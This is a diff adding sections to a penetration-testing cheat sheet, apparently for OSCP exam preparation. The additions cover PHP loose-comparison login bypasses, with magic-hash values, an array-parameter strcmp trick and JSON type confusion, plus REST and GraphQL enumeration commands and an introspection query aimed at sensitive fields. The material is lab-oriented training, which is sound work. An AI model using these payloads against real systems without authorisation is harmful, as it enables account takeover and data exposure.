@@ -215,7 +215,37 @@ python3 jwt_tool.py <JWT> -T           # interactive tamper/forge tool   [PARITY
 **Where it leads:** forged admin token → privileged access.
 
 ## [WEB-AUTHBYPASS]  ways to get past a login
-SQLi auth bypass (`[SQLI]`) · default/weak creds · password-reset token flaws · "forced browsing" straight to an authenticated page · cookie/`role` tampering · JWT forging (`[WEB-JWT]`) · HTTP verb tampering · 403-bypass tricks (`[WEB-403-BYPASS]`) · 2FA bypass.
+SQLi auth bypass (`[SQLI]`) · default/weak creds · password-reset token flaws · "forced browsing" straight to an authenticated page · cookie/`role` tampering · JWT forging (`[WEB-JWT]`) · HTTP verb tampering · 403-bypass tricks (`[WEB-403-BYPASS]`) · 2FA bypass · **PHP type juggling** (below).
+
+### [WEB-TYPE-JUGGLING]  PHP loose comparison (`==`) auth bypass  — a classic OSCP web trick
+PHP's `==` compares *loosely*: it converts types before comparing, which breaks naive auth checks. You get the source (via LFI/`.git`/backup) and see code like `if ($_POST['pass'] == $stored)` or `if (strcmp($_POST['pass'],$stored)==0)` or `if (md5($pass)==$known)`. Abuse it:
+```
+# 1) MAGIC HASHES — two different strings whose md5/sha1 both start with "0e..." are treated as 0==0 (true).
+#    If the check is  md5($input) == $hash  and $hash is a "0e" magic hash, send a value whose md5 is also 0e...:
+#      md5("240610708") = 0e462097431906509019562988736854   → compares equal to ANY other 0e... hash
+#      send pass=240610708  (or 'QNKCDZO', or sha1 magic: 'aaroZmOk')
+# 2) strcmp() BYPASS — strcmp(array, string) returns NULL in old PHP; NULL==0 is true:
+#      send the param as an ARRAY:   password[]=x     (i.e. pass[]= in the POST body / ?password[]=x)
+#      → strcmp(["x"], "secret")==0  evaluates true → logged in
+# 3) JSON "type confusion" — if the app does  json_decode(...) and compares  ==  :
+#      send  {"password": true}  or  {"password": 0}  to match loosely
+# 4) == vs ===  — only '==' is vulnerable; '===' (strict) is safe. The bug is ALWAYS in the source — read it first.
+```
+> **How you'd spot it:** you can read the PHP source and the login uses `==`, `strcmp`, or a hash compare with a `0e...` value. No source = you can still *try* `password[]=` blindly against a PHP login.
+
+### [WEB-API-GRAPHQL]  REST API & GraphQL enumeration
+Modern apps expose an API — enumerate it like any other surface:
+```bash
+# REST: look for the docs/spec, then read every endpoint + method:
+feroxbuster -u http://{T} -w /usr/share/seclists/Discovery/Web-Content/api/api-endpoints.txt
+curl -s http://{T}/swagger.json ; curl -s http://{T}/openapi.json ; curl -s http://{T}/api/swagger-ui/   # auto-generated docs = free endpoint map
+curl -s http://{T}/api/ ; curl -s http://{T}/v1/ ; curl -s http://{T}/api/v2/users   # try versions; look for IDOR [WEB-IDOR]
+# GraphQL (usually /graphql or /api/graphql): INTROSPECTION dumps the whole schema:
+curl -s http://{T}/graphql -H 'Content-Type: application/json' -d '{"query":"{__schema{types{name fields{name}}}}"}'
+#   → read the schema → query sensitive fields (users, passwords, tokens); try mutations for auth bypass/registration
+#   tools: graphw00f (fingerprint), graphql-voyager/InQL (map). If introspection is off, brute field names.
+```
+**Leads to:** leaked endpoints → IDOR/broken-auth/injection; GraphQL schema → sensitive queries/mutations. `[WEB-IDOR]`, `[WEB-AUTHBYPASS]`.
 
 ## [WEB-XSS]  Cross-Site Scripting  (rarely the OSCP path — just recognise it)
 Reflected/stored/DOM XSS runs your JavaScript in a victim's browser. **Low value on OSCP** because there's usually no real victim to attack — unless the box simulates an admin who visits pages. Test with `<script>alert(1)</script>`; only useful for session theft/CSRF when a victim exists.
